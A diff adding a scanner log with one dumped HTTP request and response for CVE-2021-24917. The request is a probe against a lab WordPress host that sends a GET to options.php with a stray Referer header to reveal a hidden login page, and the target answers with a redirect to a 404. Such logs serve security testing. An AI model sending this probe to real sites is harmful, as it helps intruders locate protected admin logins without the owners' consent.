@@ -1,0 +1,22 @@
+[CVE-2021-24917] Dumped HTTP request for http://case-scm.lab.test:18080/wp-admin/options.php
+
+
+GET /wp-admin/options.php HTTP/1.1
+Host: case-scm.lab.test:18080
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.9; rv:30.0) Gecko/20100101 Firefox/30.0
+Referer: something
+Accept-Encoding: gzip
+
+
+[CVE-2021-24917] Dumped HTTP response http://case-scm.lab.test:18080/wp-admin/options.php
+
+HTTP/1.1 302 Found
+Connection: keep-alive
+Content-Type: text/html; charset=UTF-8
+Date: Tue, 10 Nov 2026 15:58:02 GMT
+Location: http://case-scm.lab.test:18080/?404
+Server: Apache/2.4.54 (Debian)
+X-Powered-By: PHP/7.4.33
+Content-Length: 0
+
+
